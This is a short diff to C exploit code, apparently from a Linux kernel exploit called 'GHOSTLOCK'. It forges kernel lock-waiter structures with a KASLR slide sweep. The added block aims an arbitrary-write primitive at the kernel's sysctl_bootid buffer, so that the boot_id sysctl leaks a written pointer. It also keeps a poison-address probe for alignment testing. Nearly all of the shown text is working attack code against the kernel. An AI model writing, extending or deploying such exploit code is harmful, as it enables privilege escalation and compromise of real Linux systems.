@@ -497,6 +497,18 @@ static void slide_stamp_build(int k) {
   q[8] = 130;                 /* waiter->prio: never equals a nice-class
                                  task prio (120..129) so every fire walks */
   q[9] = 0;                   /* waiter->deadline */
+  /* Validation payload: point W1 at the sysctl_bootid BUFFER instead of the
+   * ctl_table .data slot. Then the boot_id sysctl serves our written qword
+   * directly (the UUID text shows the pointer), the "boot_id" procname stays
+   * intact so a fresh lookup still works, and W2 lands in the mirror page. */
+  if (getenv("GHOSTLOCK_PAYLOAD")) {
+    q[0] = mirror;                            /* P (readable, P+8 writable) */
+    q[1] = 0;
+    q[2] = SLIDE_SYSCTL_BOOTID_IMAGE + sweep; /* C = &sysctl_bootid */
+    q[3] = mirror;
+    q[4] = 0;
+    q[5] = SLIDE_SYSCTL_BOOTID_IMAGE + sweep;
+  }
   if (getenv("GHOSTLOCK_POISON"))
     q[7] = 0xdead0000ULL;    /* alignment probe: the walk's trylock on
                               * waiter->lock faults here iff the stamp
